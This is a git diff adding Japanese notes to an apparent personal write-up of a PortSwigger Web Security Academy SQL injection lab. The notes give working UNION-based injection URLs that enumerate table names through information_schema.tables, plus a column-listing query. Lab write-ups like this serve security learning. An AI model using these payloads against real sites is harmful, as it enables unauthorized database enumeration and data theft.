@@ -220,4 +220,19 @@ MyDatabase dbo Users Password varchar
 
 リクエストのタプル数は２個。Oracleではない。
 
+information_schema.tablesをググると、table_nameというタプルがあることがわかるので、下記Union Attackでテーブル一覧を取得できる、。
+```
+https://ac8b1fc51f2c5ba2c0998fe300c70049.web-security-academy.net/filter?category=Pets%27+union+select+table_name,null+from+information_schema.tables--
+```
+
+```
+https://ac8b1fc51f2c5ba2c0998fe300c70049.web-security-academy.net/filter?category=Pets%27+union+select+table_name,null+from+information_schema.tables+WHERE table_name='user_mappings'--
+
+
+SELECT * FROM information_schema.columns WHERE table_name = 'Users'
+```
+
+
 https://portswigger.net/web-security/sql-injection/examining-the-database/lab-listing-database-contents-non-oracle
+
+
